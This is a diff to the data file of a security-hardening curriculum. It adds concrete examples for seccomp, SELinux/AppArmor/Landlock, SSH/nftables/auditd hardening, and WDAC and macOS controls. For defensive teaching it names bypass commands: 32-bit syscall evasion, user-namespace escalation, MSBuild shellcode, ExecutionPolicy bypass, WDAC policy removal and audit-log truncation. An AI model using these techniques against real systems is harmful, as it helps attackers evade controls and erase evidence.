@@ -12,6 +12,12 @@ export const stage5Techniques: Technique[] = [
       "Kernel rules keep each Linux process to approved files, network access, and syscalls. Then post-exploitation remote code execution (RCE) cannot gain kernel privileges or reach other hosts.",
     mentalModel:
       "Discretionary Access Control (DAC) in standard Linux grants permissions by user and group only. An attacker who compromises a web worker or root daemon takes all of that user's access. SELinux and AppArmor add Mandatory Access Control (MAC) checks in Linux Security Modules (LSM) hooks. A process cannot bypass these checks. seccomp-bpf allows only listed syscalls. This cuts the blast radius in user space and in the kernel.",
+    instantExamples: {
+      small:
+        "A confined `httpd_t` process running as root tries `cat /etc/shadow` (`shadow_t`) -> kernel LSM returns `EACCES` because no `allow httpd_t shadow_t:file read;` rule exists.",
+      tricky:
+        "A seccomp allowlist that omits `seccomp_data.arch` verification lets an x86_64 process invoke 32-bit `int 0x80` syscall `11` (`execve`) when the filter only blocked 64-bit syscall `59`.",
+    },
     standards: [
       "CIS Distribution Independent Linux Benchmark",
       "NIST SP 800-190 (Container Security)",
@@ -26,6 +32,8 @@ export const stage5Techniques: Technique[] = [
           "SELinux labels every process (domain) and kernel object (type) with security contexts, denying all interactions lacking an explicit allow rule even when the process runs as UID 0. Multi-Category Security (MCS) assigns unique category pairs (such as s0:c123,c456) to each container so a breakout from one container cannot read volumes labeled for another.",
         keyMechanism:
           "LSM hooks validate (subject_domain, target_type, object_class, permission) against compiled kernel policy before VFS or socket operations proceed.",
+        example:
+          "Container A runs as `container_t:s0:c101,c202` and Container B mounts a volume labeled `container_file_t:s0:c303,c404`; even if Container A escapes chroot as UID `0`, MCS denies `openat` because the category pairs do not match.",
       },
       {
         title: "AppArmor Path Profiles & Complain-to-Enforce Rollout",
@@ -33,6 +41,8 @@ export const stage5Techniques: Technique[] = [
           "AppArmor attaches confinement profiles directly to executable paths rather than filesystem extended attributes, simplifying deployment on Debian, Ubuntu, and container runtimes. Engineers record benign runtime needs in complain mode before switching profiles to enforce mode.",
         keyMechanism:
           "Path-based rules mediate file read/write/mmap(PROT_EXEC), capabilities, and socket families using aa-complain, aa-logprof, and aa-enforce.",
+        example:
+          "Run `aa-complain /usr/sbin/nginx`, replay staging traffic, run `aa-logprof` to approve `/var/cache/nginx/** rw`, then run `aa-enforce /usr/sbin/nginx` so an injected `/tmp/payload` `execve` hits `DENIED`.",
       },
       {
         title: "seccomp-bpf Syscall Allowlisting",
@@ -40,6 +50,8 @@ export const stage5Techniques: Technique[] = [
           "Secure Computing Mode with Berkeley Packet Filters (seccomp-bpf) evaluates the syscall number, the architecture, and scalar register arguments at kernel entry, returning an errno (usually EPERM) or killing the thread with SIGSYS for unapproved calls. Blocking risky syscalls like `bpf`, `ptrace`, `keyctl`, `kexec_load`, and `unshare` removes entire classes of kernel exploits. Scalar argument checks can also restrict `socket()` to AF_INET, AF_INET6, and AF_UNIX, which closes the AF_NETLINK (nf_tables) and AF_PACKET paths used by many local privilege escalations.",
         keyMechanism:
           "The filter is installed with `seccomp(SECCOMP_SET_MODE_FILTER)` after `PR_SET_NO_NEW_PRIVS` and runs on every syscall against `struct seccomp_data` (`nr`, `arch`, `args[6]`). The Docker/containerd RuntimeDefault profile is default-deny: it allows about 300+ calls and blocks about 40+ (such as `kexec_load`, `add_key`, `keyctl`, `open_by_handle_at`, and `mount`/`unshare`/`bpf` unless the container holds CAP_SYS_ADMIN).",
+        example:
+          "Adding an argument rule allowing `socket(AF_INET, ...)` (`a0=2`) while default-denying all other domains makes `socket(AF_NETLINK, SOCK_RAW, 0)` (`a0=16`) fail immediately with `EPERM`, blocking `nf_tables` kernel exploits.",
       },
       {
         title: "Landlock LSM for Unprivileged Process Self-Sandboxing",
@@ -47,6 +59,8 @@ export const stage5Techniques: Technique[] = [
           "Landlock enables any unprivileged process (without root or CAP_SYS_ADMIN) to restrict its own future filesystem and TCP port access before processing untrusted input. Unlike seccomp, Landlock inspects resolved kernel inode and network objects directly, avoiding pointer-dereference races.",
         keyMechanism:
           "Processes call `landlock_create_ruleset`, `landlock_add_rule`, and `landlock_restrict_self` after setting `PR_SET_NO_NEW_PRIVS`. Filesystem rules exist since kernel 5.13; TCP bind/connect port rules need Landlock ABI v4 (kernel 6.7+), so probe the ABI version and degrade safely.",
+        example:
+          "Before parsing an untrusted PDF, a non-root worker calls `landlock_restrict_self()` allowing `LANDLOCK_ACCESS_FS_READ_FILE` only on `/var/spool/pdfs`; later RCE calling `openat(\"/etc/passwd\")` fails with `EACCES` without needing `CAP_SYS_ADMIN`.",
       },
       {
         title: "Wiring MAC and seccomp into Docker and Kubernetes",
@@ -54,6 +68,8 @@ export const stage5Techniques: Technique[] = [
           "Container runtimes apply these controls per workload. Docker uses `--security-opt seccomp=<file>`, `apparmor=<profile>`, and `label=type:<type>`. Kubernetes uses `securityContext.seccompProfile` (`RuntimeDefault` or `Localhost`), `securityContext.appArmorProfile` (a first-class field since v1.30, replacing the old annotation), and `seLinuxOptions`. Without explicit settings, Kubernetes runs pods as `Unconfined` for seccomp unless the kubelet `--seccomp-default` flag is enabled.",
         keyMechanism:
           "The kubelet passes the profile to containerd or CRI-O, and runc loads the seccomp filter and switches the AppArmor or SELinux label just before it calls `execve` on the container entrypoint.",
+        example:
+          "Setting `securityContext.seccompProfile.type: RuntimeDefault` and `securityContext.appArmorProfile.type: Localhost` (`localhostProfile: k8s-pdf-worker`) makes `runc` load both profiles right before `execve` of the container entrypoint.",
       },
     ],
     practicalExample: {
@@ -129,21 +145,29 @@ export const stage5Techniques: Technique[] = [
         title: "SELinux Permissive or AppArmor Complain Mode Leaves Zero Enforcement",
         detail:
           "Administrators frequently set SELinux to permissive (setenforce 0) during debugging and forget to revert it, or ship Kubernetes nodes without AppArmor loaded in the kernel; audits must check live kernel enforcement status, not just config files.",
+        example:
+          "`/etc/selinux/config` still says `SELINUX=enforcing`, yet `getenforce` returns `Permissive` weeks after an engineer ran `setenforce 0` during an incident and never rebooted or ran `setenforce 1`.",
       },
       {
         title: "32-Bit Compat Syscall ABI Confusion on x86_64",
         detail:
           "If a hand-written seccomp-bpf filter only checks x86_64 syscall numbers without validating `seccomp_data.arch` (AUDIT_ARCH_X86_64), an attacker can invoke 32-bit `int 0x80` syscalls whose numbers map to different kernel calls. x32 ABI calls share AUDIT_ARCH_X86_64 but set bit 0x40000000 in the number, so filters must also reject that bit. libseccomp and OCI runtimes handle both when `architectures` is set correctly.",
+        example:
+          "A custom BPF filter denies syscall `59` (`execve` on x86_64), so an exploit invokes `int 0x80` with `eax=11` (32-bit `execve`) or sets the x32 bit `0x40000000 | 59` and bypasses the rule.",
       },
       {
         title: "Kubernetes Pods Run Unconfined Unless You Opt In",
         detail:
           "Docker applies its default seccomp profile, but Kubernetes historically ran pods with seccomp `Unconfined` and only applies RuntimeDefault when the pod sets it or the kubelet has `--seccomp-default` enabled. Teams that migrate from Docker to Kubernetes often lose seccomp silently. The Restricted Pod Security Standard requires an explicit RuntimeDefault or Localhost profile.",
+        example:
+          "Moving an API from `docker run` (which applies `RuntimeDefault`) to an EKS node without `--seccomp-default` leaves `Seccomp: 0` in `/proc/1/status` until `seccompProfile.type: RuntimeDefault` is set on the pod.",
       },
       {
         title: "AppArmor Profiles Must Exist on Every Node Before Scheduling",
         detail:
           "A pod that references a `Localhost` AppArmor or seccomp profile fails to start on any node where the profile is not loaded. Distribute profiles with a DaemonSet (for example the Security Profiles Operator) and gate rollout on profile presence, or a node-pool upgrade becomes an outage.",
+        example:
+          "An autoscaler adds a fresh node missing `/etc/apparmor.d/k8s-pdf-worker`, and every newly scheduled pod referencing `localhostProfile: k8s-pdf-worker` stalls in `Blocked` / `CreateContainerError`.",
       },
     ],
     edgeCases: [
@@ -153,6 +177,8 @@ export const stage5Techniques: Technique[] = [
           "Developers sometimes try to use seccomp-bpf to allow openat() only on specific file paths, but seccomp-bpf cannot safely dereference user-space pointer arguments because another thread can overwrite the string buffer between the BPF check and the kernel copy_from_user() call.",
         mitigation:
           "Never rely on seccomp-bpf for path or payload inspection; inspect only scalar register arguments (such as socket domain AF_INET vs AF_NETLINK) in seccomp and delegate all path/inode rules to SELinux, AppArmor, or Landlock LSM.",
+        example:
+          "Thread 1 calls `openat(AT_FDCWD, buf, O_RDONLY)` with `buf=\"/app/ok.txt\"`; after a user-space `SECCOMP_RET_USER_NOTIF` check approves `buf`, Thread 2 overwrites `buf` to `\"/etc/shadow\"` before the kernel reads it.",
       },
       {
         title: "Unprivileged User Namespaces (CLONE_NEWUSER) Bypassing Capability Drops",
@@ -160,6 +186,8 @@ export const stage5Techniques: Technique[] = [
           "Even when all Linux capabilities are dropped, an application allowed to call unshare(CLONE_NEWUSER) can create a new user namespace where it holds full virtual CAP_SYS_ADMIN and trigger kernel vulnerabilities inside network namespaces or nf_tables.",
         mitigation:
           "Deny unshare, setns, and clone with CLONE_NEWUSER in the seccomp profile, and enable Ubuntu/kernel AppArmor unprivileged_userns restrictions on host nodes.",
+        example:
+          "Inside a pod with `capabilities.drop: [\"ALL\"]`, running `unshare -Urm` (`CLONE_NEWUSER`) grants virtual `CapEff: 000001ffffffffff` inside the child namespace, unlocking `nf_tables` `netlink` bugs.",
       },
       {
         title: "Missing Error-Path Syscalls Causing Crash Loops in Production",
@@ -167,6 +195,8 @@ export const stage5Techniques: Technique[] = [
           "A seccomp allowlist generated solely from happy-path unit tests omits syscalls needed only during DNS fallback, TLS certificate reload, or graceful OOM handling, causing SIGSYS crashes under rare production load.",
         mitigation:
           "Roll out new profiles using SCMP_ACT_LOG first to collect missing syscalls from staging chaos tests, and prefer SCMP_ACT_ERRNO over SCMP_ACT_KILL_PROCESS where graceful error handling is desired.",
+        example:
+          "A happy-path seccomp allowlist omits `sendto` over TCP fallback (`socket` + `connect`) for DNS >512 bytes; when an upstream TXT record grows, the worker receives `SIGSYS` and enters `CrashLoopBackOff`.",
       },
     ],
     detection: [
@@ -174,21 +204,29 @@ export const stage5Techniques: Technique[] = [
         source: "Linux audit log (auditd) / kernel ring buffer",
         signal:
           "SELinux `type=AVC ... denied` or AppArmor `apparmor=\"DENIED\"` records for a confined service, especially `comm=sh`, `execute` on `/tmp` or `/dev/shm`, or `name_connect` to unexpected ports. A burst from one container right after deploy is usually a missing rule; a burst on a stable release is a likely exploit attempt.",
+        example:
+          "`type=AVC msg=audit(1730001204.11:482): avc: denied { execute } for pid=4192 comm=\"pdf-worker\" name=\"sh\" scontext=system_u:system_r:container_t:s0:c101,c202 tcontext=system_u:object_r:bin_t:s0 tclass=file permissive=0`.",
       },
       {
         source: "Kernel audit SECCOMP records (type=1326) and Falco / Tetragon",
         signal:
           "Records with `syscall=272` (unshare), `321` (bpf), `250` (keyctl), or `syscall=41 a0=10` (socket AF_NETLINK) from an application workload. ERRNO denials are silent by default, so run a parallel canary with SCMP_ACT_LOG or use an eBPF sensor to see blocked calls.",
+        example:
+          "`type=SECCOMP msg=audit(1730001210.55:489): auid=4294967295 uid=65532 comm=\"python3\" sig=0 arch=c000003e syscall=272 compat=0 ip=0x7f9a1c code=0x7ffc0000` (`SCMP_ACT_LOG` on `unshare`).",
       },
       {
         source: "Configuration drift scanners (OpenSCAP, Kubescape, kube-bench, config management)",
         signal:
           "`getenforce` returns Permissive, `aa-status` shows profiles in complain mode, `/sys/module/apparmor/parameters/enabled` is `N`, or pods appear with `seccompProfile: Unconfined` or no profile. False positive: a documented, time-boxed debug window.",
+        example:
+          "Kubescape reports `Control C-0055 FAILED: pod payments/pdf-worker has spec.securityContext.seccompProfile=nil (Unconfined)` while host check returns `getenforce -> Permissive`.",
       },
       {
         source: "EDR process telemetry",
         signal:
           "Execution of `setenforce 0`, `aa-disable`, `aa-complain`, `apparmor_parser -R`, or edits to `/etc/selinux/config` outside a change ticket. These are direct attempts to remove the control (ATT&CK T1562.001).",
+        example:
+          "EDR process event logs `uid=0 parent=bash cmdline=\"setenforce 0\"` followed 4 seconds later by `cmdline=\"apparmor_parser -R /etc/apparmor.d/usr.sbin.nginx\"` outside any change ticket.",
       },
     ],
     handsOnPractice: {
@@ -215,6 +253,12 @@ export const stage5Techniques: Technique[] = [
       "Run few network services. Use SSH login that requires cryptographic keys. Set nftables to deny all traffic by default. Set secure kernel sysctls. Turn on auditd logging that attackers cannot erase. This supports CIS compliance.",
     mentalModel:
       "Default Linux installs favor easy setup: password SSH login, many listening daemons, open sysctl defaults, and little kernel logging. Hardening removes listeners and credential paths before attackers connect. The Linux audit daemon (auditd) records file reads, sudo use, and module loads. Attackers cannot easily remove this record.",
+    instantExamples: {
+      small:
+        "Adding `PasswordAuthentication no` in `/etc/ssh/sshd_config.d/10-hardening.conf` and `policy drop` in `table inet filter` immediately turns password SSH probes into `Permission denied (publickey)` and drops scans on both IPv4 and IPv6.",
+      tricky:
+        "Saving `PasswordAuthentication no` in `/etc/ssh/sshd_config.d/99-hardening.conf` silently fails on Ubuntu cloud images because `50-cloud-init.conf` is parsed earlier and OpenSSH keeps the first value it reads.",
+    },
     standards: [
       "CIS Linux Benchmarks (RHEL / Ubuntu / Debian)",
       "CIS Controls v8.1 Control 4 & Control 8",
@@ -228,6 +272,8 @@ export const stage5Techniques: Technique[] = [
           "Disable root login, password authentication, keyboard-interactive fallback, and X11/agent forwarding in sshd_config. Enforce Ed25519 or hardware-backed FIDO2 (sk-ssh-ed25519) keys alongside strict AllowUsers/AllowGroups scoping and short LoginGraceTime.",
         keyMechanism:
           "sshd verifies asymmetric public-key signatures over session transcripts without ever transmitting reusable secrets across the wire.",
+        example:
+          "Configuring `AuthenticationMethods publickey`, `PermitRootLogin no`, and `AllowAgentForwarding no` ensures a compromised downstream bastion cannot hijack your forwarded `SSH_AUTH_SOCK` to pivot back to production.",
       },
       {
         title: "Host Firewalling with Default-Deny nftables",
@@ -235,6 +281,8 @@ export const stage5Techniques: Technique[] = [
           "Replace legacy per-protocol iptables scripts with unified inet-family nftables policies that drop unexpected inbound and outbound traffic across both IPv4 and IPv6 atomically. Explicit egress allowlists block reverse shells and unapproved C2 destinations.",
         keyMechanism:
           "Atomic netfilter table swaps (nft -f) apply stateful conntrack established/related rules across ip and ip6 simultaneously.",
+        example:
+          "Running `nft -f /etc/nftables.conf` swaps `table inet filter` in one kernel transaction, enforcing `tcp dport 22 accept` and outbound port `443` only across both IPv4 and IPv6 with zero unguarded gap.",
       },
       {
         title: "Kernel Sysctl Hardening & Package Minimization",
@@ -242,6 +290,8 @@ export const stage5Techniques: Technique[] = [
           "Remove compilers, netcat, telnet, and unused network daemons (rpcbind, avahi, cups) from production servers and disable unneeded systemd units. Tune sysctl parameters to enforce full ASLR (`kernel.randomize_va_space=2`), restrict ptrace (`kernel.yama.ptrace_scope=2`), hide kernel pointers (`kernel.kptr_restrict=2`), restrict `dmesg` (`kernel.dmesg_restrict=1`), and block unprivileged BPF (`kernel.unprivileged_bpf_disabled=1`).",
         keyMechanism:
           "Kernel runtime tunables close information-disclosure and process-injection primitives without requiring kernel recompilation.",
+        example:
+          "Setting `kernel.yama.ptrace_scope = 2` and `kernel.unprivileged_bpf_disabled = 1` blocks a compromised web user from attaching `gdb`/`ptrace` to sibling processes or loading unprivileged eBPF programs.",
       },
       {
         title: "auditd Immutable Rules & OpenSCAP Compliance Verification",
@@ -249,6 +299,8 @@ export const stage5Techniques: Technique[] = [
           "Configure auditd rules to log reads/writes to /etc/shadow, sudoers edits, kernel module loads (init_module), and privileged execve invocations, then lock rules with -e 2 until reboot. Automate drift verification with OpenSCAP against official CIS SCAP profiles.",
         keyMechanism:
           "Kernel audit subsystem emits structured SYSCALL/PATH records tagged with auid (original login UID) that persists across su/sudo transitions.",
+        example:
+          "With `-a always,exit -F arch=b64 -S execve -F euid=0 -F auid>=1000 -F auid!=unset -k root_cmd_audit` and `-e 2`, running `sudo cat /etc/shadow` logs `auid=1001 uid=0`, and `auditctl -D` returns `Operation not permitted`.",
       },
       {
         title: "journald Persistence, Sealing & Off-Host Forwarding",
@@ -256,6 +308,8 @@ export const stage5Techniques: Technique[] = [
           "journald keeps logs in volatile `/run/log/journal` on some distributions, so a reboot erases evidence. Set `Storage=persistent`, cap disk use with `SystemMaxUse`, enable Forward Secure Sealing (`journalctl --setup-keys`, `Seal=yes`) for tamper evidence, and ship both journald and `/var/log/audit/audit.log` off-host with `systemd-journal-upload`, rsyslog over TLS, or an agent such as Auditbeat or Fluent Bit.",
         keyMechanism:
           "FSS chains HMAC seals over journal epochs with a key that rotates forward, so `journalctl --verify` detects edits made after a seal even by root; only off-host copies prevent deletion.",
+        example:
+          "After `journalctl --setup-keys` and `Seal=yes`, even a root attacker who edits `/var/log/journal/*/*.journal` trips `FAIL: Entry ... corrupted` during `journalctl --verify --verify-key=<key>`.",
       },
     ],
     practicalExample: {
@@ -365,21 +419,29 @@ augenrules --load`,
         title: "Forgetting Remote Log Forwarding Makes Local auditd Erasable",
         detail:
           "If an attacker gains root, they can stop forwarding or truncate local files before reboot even with -e 2 active; always stream auditd and journald telemetry off-host in real time.",
+        example:
+          "A root attacker cannot flush `-e 2` rules, so they run `truncate -s 0 /var/log/audit/audit.log` and erase local evidence because rsyslog/Auditbeat off-host streaming was never configured.",
       },
       {
         title: "Excessive execve Auditing Causes High CPU & Dropped Backlog Events",
         detail:
           "Auditing every execve syscall across busy build or container nodes floods the audit ring buffer; scope execve rules to euid=0 and human login auid ranges, and increase -b backlog buffers.",
+        example:
+          "An unscoped `-a always,exit -F arch=b64 -S execve` rule on a Jenkins build host fires 10,000 compiler forks per minute, causing `auditctl -s` to show `lost 48210` and silently drop real intrusion logs.",
       },
       {
         title: "OpenSSH Uses the First Value It Reads",
         detail:
           "sshd keeps the first occurrence of most keywords. Ubuntu includes `/etc/ssh/sshd_config.d/*.conf` at the top of `sshd_config`, and cloud images may ship `50-cloud-init.conf` with `PasswordAuthentication yes`. A hardening file named `99-*.conf` therefore loses silently. Name it `10-*.conf` and always confirm the effective value with `sshd -T`.",
+        example:
+          "`sshd -T | grep passwordauthentication` still outputs `passwordauthentication yes` because `/etc/ssh/sshd_config.d/50-cloud-init.conf` overrides `/etc/ssh/sshd_config.d/99-cis.conf`.",
       },
       {
         title: "auditd Failure Mode Choice (-f) Trades Availability for Evidence",
         detail:
           "`-f 2` panics the kernel when audit records cannot be written, which an attacker can trigger as a denial of service by filling the backlog. Most fleets use `-f 1` (printk) plus alerting on the `lost` counter from `auditctl -s`, and reserve `-f 2` for high-assurance systems.",
+        example:
+          "Setting `-f 2` on a public web host lets a flood of triggered audit events fill `-b 8192` and crash the server with `Kernel panic - not syncing: audit: backlog limit exceeded`.",
       },
     ],
     edgeCases: [
@@ -389,6 +451,8 @@ augenrules --load`,
           "Teams using legacy iptables scripts forget ip6tables, leaving SSH or internal admin ports exposed over IPv6, or run sequential flush commands that briefly expose all ports during reload.",
         mitigation:
           "Use nftables inet tables loaded atomically via nft -f so IPv4 and IPv6 share one policy with zero reload race window.",
+        example:
+          "A legacy script runs `iptables -P INPUT DROP` without `ip6tables`, so `nmap -6 -p 9100 <host-ipv6>` connects straight to an internal Prometheus exporter over IPv6.",
       },
       {
         title: "auditd -e 2 Immutability Blocking Emergency Rule Tuning",
@@ -396,6 +460,8 @@ augenrules --load`,
           "Setting -e 2 locks the kernel audit configuration until a full system reboot; a typo or noisy watch rule cannot be adjusted live in production.",
         mitigation:
           "Test rules in staging without `-e 2` (load with `augenrules --load`, inspect `auditctl -l`, and watch `auditctl -s` for `lost` events under load), then add `-e 2` to the golden image. Note that `augenrules --check` only reports whether rules need regenerating; it does not validate rule logic.",
+        example:
+          "Pushing a typo'd `-w /var/log -p rwxa` rule alongside `-e 2` causes an infinite audit feedback loop that cannot be cleared with `auditctl -D` until the server is rebooted.",
       },
       {
         title: "SSH Match Directive Swallowing Subsequent Global Settings",
@@ -403,6 +469,8 @@ augenrules --load`,
           "Appending global options like AuthenticationMethods publickey at the bottom of sshd_config after a Match User or Match Address block restricts those options only to that Match stanza.",
         mitigation:
           "Place drop-in files numerically early (/etc/ssh/sshd_config.d/10-global.conf) before any Match blocks and verify with sshd -T.",
+        example:
+          "Appending `PasswordAuthentication no` after `Match User sftp-backup` at the bottom of `/etc/ssh/sshd_config` disables passwords only for `sftp-backup` while leaving all other users open to password login.",
       },
       {
         title: "32-Bit Syscall ABI Evading 64-Bit-Only Audit Rules",
@@ -410,6 +478,8 @@ augenrules --load`,
           "An audit rule written only for `arch=b64` does not match a 32-bit `execve` issued through `int 0x80` on an x86_64 host, because the 32-bit ABI uses different syscall numbers. Attackers with a static 32-bit binary can run privileged commands without a `root_cmd_audit` record.",
         mitigation:
           "Write every syscall rule twice (`-F arch=b64` and `-F arch=b32`), or disable IA-32 emulation where unused (`ia32_emulation=0` boot parameter on kernels 6.7+).",
+        example:
+          "Running a static 32-bit `i386` binary (`gcc -m32`) as root executes `int 0x80` (`execve`, syscall `11`) with zero `root_cmd_audit` log entries when only `-F arch=b64` rules are loaded.",
       },
     ],
     detection: [
@@ -417,21 +487,29 @@ augenrules --load`,
         source: "auditd records via SIEM (Auditbeat, Laurel, ausearch)",
         signal:
           "Key `identity_tamper` or `priv_esc_config` writes outside a change window, and `root_cmd_audit` records where a human auid runs shells, `useradd`, `chattr`, or `insmod`. False positive: configuration management runs; allowlist the automation auid and alert on everything else.",
+        example:
+          "`type=SYSCALL msg=audit(1730002100.22:912): arch=c000003e syscall=59 success=yes auid=1004 uid=0 euid=0 comm=\"useradd\" exe=\"/usr/sbin/useradd\" key=\"root_cmd_audit\"`.",
       },
       {
         source: "sshd logs in journald / /var/log/auth.log",
         signal:
           "Any `Accepted password` or `Accepted publickey for root` line, which should be impossible after hardening and means config drift. Also alert on more than 20 `Invalid user` or `Failed publickey` lines per source IP per minute.",
+        example:
+          "`sshd[2841]: Accepted password for deploy from 198.51.100.24 port 51204 ssh2` on a host hardened to `AuthenticationMethods publickey` proves immediate config drift.",
       },
       {
         source: "auditd and log-pipeline health telemetry",
         signal:
           "`auditctl -s` shows `enabled` not equal to 2 or a rising `lost` counter, `type=DAEMON_END` or `CONFIG_CHANGE` records, or no events from a host for more than 5 minutes at the SIEM. These indicate blinding attempts (ATT&CK T1562.012, T1070.002). False positive: planned reboots.",
+        example:
+          "`type=DAEMON_END msg=audit(1730002311.09:940): op=terminate auid=1004 pid=5512 subj=unconfined res=success` or `auditctl -s` output showing `enabled 0` / `lost 1240`.",
       },
       {
         source: "nftables drop logs and scheduled OpenSCAP / Lynis scans",
         signal:
           "`nft-out-drop` entries to unusual ports (4444, 1337, high random ports) from a server process suggest a reverse shell blocked by egress policy. A drop in OpenSCAP score or a ruleset hash different from the golden image indicates drift.",
+        example:
+          "Kernel log emits `nft-out-drop IN= OUT=eth0 SRC=10.20.1.15 DST=203.0.113.77 PROTO=TCP SPT=49812 DPT=4444 SYN`, indicating a blocked reverse-shell egress attempt.",
       },
     ],
     handsOnPractice: {
@@ -458,6 +536,12 @@ augenrules --load`,
       "Protect boot and disk with cryptographic integrity checks. Keep settings at an approved baseline and fix drift. Allow only signed apps and scripts on Windows and macOS endpoints and servers. This stops LOLBins and commodity malware.",
     mentalModel:
       "Denylist antivirus only knows malware that you recognize. Attackers change their payloads or abuse signed system tools such as PowerShell, mshta, and osascript. Baseline hardening locks the platform trust anchors: BitLocker or FileVault, Secure Boot, SIP, and Gatekeeper. Then only approved apps can run: Windows Defender Application Control (WDAC) on Windows and notarized or MDM-approved apps on macOS. Configuration baselines such as Windows Server 2025 OSConfig fix drift.",
+    instantExamples: {
+      small:
+        "With WDAC enforced, running an unsigned `C:\\Temp\\beacon.exe` is blocked by `CI.dll` (Event ID `3077`) and untrusted PowerShell sessions drop to `ConstrainedLanguage`, rejecting `Add-Type`.",
+      tricky:
+        "`Set-ExecutionPolicy Restricted` blocks zero attackers because `powershell.exe -ExecutionPolicy Bypass -EncodedCommand <b64>` still runs in `FullLanguage` mode unless WDAC/AppLocker is active.",
+    },
     standards: [
       "CIS Controls v8.1 Control 2 & Control 4",
       "CIS Microsoft Windows & Apple macOS Benchmarks",
@@ -471,6 +555,8 @@ augenrules --load`,
           "Windows Server 2025 introduces OSConfig to apply Microsoft-curated security baselines (Domain Controller, Member Server, Workgroup) declaratively and continuously detect and revert configuration drift without fragile manual GPO sprawl.",
         keyMechanism:
           "Desired-state engines periodically reconcile registry, service, and firewall settings against signed baseline definitions.",
+        example:
+          "After `Set-OSConfigDesiredConfiguration -Scenario SecurityBaseline/WS2025/MemberServer -Default` and `Set-OSConfigDriftControl -State Enabled`, manually re-enabling SMBv1 is automatically reverted on the next 4-hour reconciliation pass.",
       },
       {
         title: "App Control for Business (WDAC) & PowerShell Constrained Language",
@@ -478,6 +564,8 @@ augenrules --load`,
           "Windows Defender Application Control (WDAC / App Control for Business) restricts executables, DLLs, drivers, and scripts to trusted publisher certificates or managed installer paths. When WDAC is enforced, PowerShell automatically enters Constrained Language Mode (CLM) for untrusted scripts, blocking .NET/Win32 API reflection abuse.",
         keyMechanism:
           "Code Integrity (CI.dll) verifies kernel-mode and user-mode binary signatures and catalogs before mapping images into memory.",
+        example:
+          "An enforced WDAC policy trusting only Microsoft + `CorpCodeSigningRoot.cer` allows signed ops scripts to run in `FullLanguage` while forcing an unsigned macro calling `[System.Reflection.Assembly]::Load()` to fail in `ConstrainedLanguage`.",
       },
       {
         title: "macOS SIP, Signed System Volume (SSV) & Gatekeeper",
@@ -485,6 +573,8 @@ augenrules --load`,
           "macOS protects core OS binaries via System Integrity Protection (SIP) and cryptographic Signed System Volume seals, while Gatekeeper enforces Apple notarization and Developer ID checks on downloaded apps. Enterprises layer MDM profiles to restrict kernel/system extensions and TCC privacy permissions.",
         keyMechanism:
           "Apple Mobile File Integrity (AMFI) and Gatekeeper validate Mach-O code signatures, notarization tickets, and MDM allowlists before launch.",
+        example:
+          "Even `sudo touch /System/Library/LaunchDaemons/evil.plist` returns `Operation not permitted` under SIP/SSV, while `spctl --assess -vv /Applications/Unsigned.app` rejects unnotarized downloads with `rejected (source=no usable signature)`.",
       },
       {
         title: "Full-Disk Encryption & DMA Protections (BitLocker / FileVault)",
@@ -492,6 +582,8 @@ augenrules --load`,
           "BitLocker (TPM + PIN + Kernel DMA Protection) and FileVault 2 encrypt data at rest against physical theft and cold-boot/Thunderbolt DMA attacks, with recovery keys escrowed securely to Entra ID, Active Directory, or MDM.",
         keyMechanism:
           "Hardware TPM/Secure Enclave seals volume encryption keys to PCR boot measurements and pre-boot authentication secrets.",
+        example:
+          "Enabling BitLocker TPM+PIN (`manage-bde -protectors -add C: -TPMAndPin`) plus Kernel DMA Protection prevents a thief with a Thunderbolt PCIe DMA device from reading memory or unlocking the drive at pre-boot.",
       },
     ],
     practicalExample: {
@@ -548,21 +640,29 @@ $ExecutionContext.SessionState.LanguageMode`,
         title: "Overly Broad Publisher Rules Allow Vulnerable Signed LOLBins",
         detail:
           "Trusting every Microsoft-signed binary without Microsoft's recommended block rules still permits attackers to abuse dual-use binaries like `msbuild.exe` or `certutil.exe`; merge the official Microsoft Vulnerable Driver and User-Mode Blocklists into your WDAC policy.",
+        example:
+          "Deploying `AllowMicrosoft.xml` without `RecommendedBlockRules.xml` lets an attacker pass a malicious `.csproj` to Microsoft-signed `C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\MSBuild.exe` and execute inline C# shellcode.",
       },
       {
         title: "Unsigned Legacy Line-of-Business Scripts Break When CLM Activates",
         detail:
           "Switching WDAC to enforce mode forces internal admin scripts into Constrained Language Mode unless they are signed by a trusted internal code-signing certificate.",
+        example:
+          "A nightly backup PowerShell script calling `New-Object System.Net.WebClient` starts throwing `Cannot create type. Only core types are supported in this language mode` until signed with the enterprise Authenticode cert.",
       },
       {
         title: "Unsigned WDAC Policies Can Be Removed by Local Administrators",
         detail:
           "If Rule Option 6 (`Enabled:Unsigned System Integrity Policy`) remains enabled, an attacker who reaches local Administrator can run `CiTool --remove-policy` or delete `.cip` files; sign production policies with an enterprise PKI certificate and require UEFI Secure Boot, while keeping a signed break-glass supplemental policy ready.",
+        example:
+          "Leaving Rule Option `6` (`Unsigned System Integrity Policy`) enabled lets an elevated attacker run `CiTool --remove-policy \"{<PolicyID>}\"` and immediately disable application allowlisting.",
       },
       {
         title: "OSConfig Drift Remediation Conflicts with Legacy GPOs",
         detail:
           "Windows Server 2025 OSConfig reconciles local desired state every 4 hours; if a domain Group Policy Object pushes contradictory registry values, the two engines oscillate continuously unless legacy overlapping GPO settings are retired.",
+        example:
+          "An old domain GPO sets `EnableMulticast = 1` (LLMNR on) every 90 minutes while OSConfig resets it to `0` every 4 hours, triggering endless compliance alerts and Event Log churn.",
       },
     ],
     edgeCases: [
@@ -572,6 +672,8 @@ $ExecutionContext.SessionState.LanguageMode`,
           "Blue teams assume `Set-ExecutionPolicy AllSigned` blocks malicious PowerShell, only to see attackers execute encoded commands inline or load scripts via `Get-Content | Invoke-Expression`.",
         mitigation:
           "Treat `ExecutionPolicy` strictly as a safety guardrail and enforce WDAC/AppLocker so Windows Code Integrity transitions untrusted sessions into Constrained Language Mode.",
+        example:
+          "Even under `Set-ExecutionPolicy AllSigned`, running `Get-Content .\\payload.ps1 | powershell.exe -Command -` or `-ExecutionPolicy Bypass` executes unsigned code in `FullLanguage` mode.",
       },
       {
         title: "macOS TCC Privacy Bypass via Insecure Electron Entitlements",
@@ -579,6 +681,8 @@ $ExecutionContext.SessionState.LanguageMode`,
           "Even with SIP enabled, attackers inject malicious dylibs via `DYLD_INSERT_LIBRARIES` into signed third-party apps that declare `com.apple.security.cs.allow-dyld-environment-variables`, inheriting the host app's Microphone, Camera, or Full Disk Access TCC grants.",
         mitigation:
           "Require Apple Notarization + Hardened Runtime via Gatekeeper, audit app entitlements before allowlisting, and restrict TCC grants centrally via MDM PPPC profiles.",
+        example:
